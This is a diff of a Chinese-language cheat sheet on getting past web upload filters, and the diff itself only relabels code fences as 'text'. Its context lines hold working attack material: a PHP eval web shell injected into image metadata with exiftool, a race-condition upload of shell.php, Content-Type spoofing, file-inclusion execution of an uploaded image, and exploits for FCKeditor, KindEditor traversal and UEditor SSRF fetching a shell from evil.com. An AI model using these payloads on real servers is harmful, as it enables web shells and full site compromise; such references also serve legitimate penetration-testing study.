@@ -12,7 +12,7 @@
 
 ### 1.1 基础检测步骤
 
-```
+```text
 1. 正常上传一张图片，确认上传成功的响应/路径
 2. 上传 PHP 文件 → 被拦截? 错误提示是什么?
 3. 根据错误提示判断是: 前端校验 | 后缀黑名单 | 内容校验 | WAF拦截
@@ -77,7 +77,7 @@ web.config 内容:  <handlers><add name="php" path="*.jpg" verb="*" modules="Fas
 
 ### 3.1 Content-Type 绕过
 
-```
+```text
 # 抓包改 Content-Type
 Content-Type: application/x-php  →  image/jpeg
 Content-Type: application/x-php  →  image/png
@@ -125,7 +125,7 @@ exiftool -Comment='<?php @eval($_POST[1]);?>' image.jpg
 
 ### 4.1 原理
 
-```
+```text
 1. 上传 shell.php → 服务器保存到 /tmp/ → 检查 → 不通过 → 删除
 2. 在 "保存" 和 "删除" 之间短时间窗口访问 /tmp/shell.php
 3. 多发并发请求 → 总有一次卡在窗口内
@@ -168,7 +168,7 @@ jhead -ce normal.jpg   # 插入 PHP 注释 (含代码)
 
 ### 5.2 配合解析漏洞 (文件包含)
 
-```
+```text
 如果目标有文件包含漏洞:
 http://target.com/page.php?file=uploads/evil.png
 → PHP 代码被执行
@@ -180,7 +180,7 @@ http://target.com/page.php?file=uploads/evil.png
 
 ### 6.1 JavaScript 前端校验
 
-```
+```text
 # 绕过方法:
 1. 抓包 → 改文件名 → 去掉 .js 拦截
 2. 直接 POST (不用浏览器) curl
@@ -201,7 +201,7 @@ http://target.com/page.php?file=uploads/evil.png
 
 ### 7.1 CKEditor / FCKEditor
 
-```
+```text
 FCKeditor < 2.6.4:
 /FCKeditor/editor/filemanager/connectors/asp/connector.asp
 → 上传目录不可控? → 尝试目录遍历
@@ -213,7 +213,7 @@ CKFinder:
 
 ### 7.2 UEditor
 
-```
+```text
 # UEditor 1.4.3.x (SSRF + 任意文件上传)
 http://target.com/ueditor/php/controller.php?action=catchimage&source[]=http://evil.com/shell.php?.jpg
 # source 参数可控 → SSRF + 上传
@@ -221,7 +221,7 @@ http://target.com/ueditor/php/controller.php?action=catchimage&source[]=http://e
 
 ### 7.3 KindEditor
 
-```
+```text
 # KindEditor 目录遍历上传
 /kindeditor/php/upload_json.php?dir=../../../
 → 上传到任意目录
@@ -283,7 +283,7 @@ AAAAAAAAAA....(2048个A)....AAAA.php   # 缓冲区溢出
 
 ### 9.1 找上传路径
 
-```
+```text
 1. 上传图片 → 右键"查看图片" → 看URL路径
 2. 查看页面源码 → <img src="/uploads/xxx.jpg">
 3. 枚举常见目录: /uploads/ /upload/ /images/ /files/ /temp/
